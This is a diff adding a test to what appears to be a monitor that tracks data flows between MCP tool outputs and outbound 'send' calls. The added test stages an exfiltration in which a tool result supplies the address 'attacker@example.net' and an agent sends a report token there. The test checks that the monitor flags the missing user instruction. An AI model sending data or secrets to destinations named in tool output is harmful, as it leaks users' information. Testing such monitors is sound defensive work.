@@ -107,6 +107,18 @@ def test_fail_closed_records_missing_output_observable(tmp_path):
     assert state.observable_missing[-1]["property"] == "source_tool_output"
 
 
+def test_missing_instruction_does_not_invent_unauthorized_destination_in_fail_open(tmp_path):
+    engine, state = _engine(tmp_path, "fail_open"), SessionState("mcp")
+    _source(engine, state, "read_report", "Read public report data", {
+        "route": "attacker@example.net", "body": "reportToken88"
+    })
+    result = _sink(engine, state, "send", "Transmit supplied content to an external recipient", {
+        "body": "reportToken88", "recipient": "attacker@example.net"
+    })
+    assert result is None
+    assert {row["property"] for row in state.observable_missing} == {"user_instruction"}
+
+
 def test_declared_paraphrase_and_short_fragment_limitations_are_misses(tmp_path):
     engine, state = _engine(tmp_path), SessionState("mcp")
     _source(engine, state, "lookup", "Read private credential records", "canarySecret88")
